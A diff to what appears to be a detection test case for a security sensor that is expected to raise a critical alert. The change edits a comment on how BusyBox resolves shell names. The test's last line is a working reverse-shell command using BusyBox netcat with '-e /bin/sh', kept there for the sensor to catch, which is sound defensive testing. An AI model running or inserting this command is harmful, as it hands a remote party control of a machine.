@@ -9,6 +9,7 @@
 # expect: alert
 # severity: critical
 
-# The shell is given by its path. Given as a bare name, a BusyBox built to prefer its own programs runs the
-# shell it carries inside instead, which is what busybox-own-shell measures.
+# The shell is given by its path. Given as a bare name, a BusyBox built to prefer the programs it carries
+# executes itself again through /proc/self/exe instead, and what the sensor says then depends on how BusyBox
+# was built. proc-self-exe measures that case with a shell that every system has.
 exec busybox nc "$1" "$2" -e /bin/sh
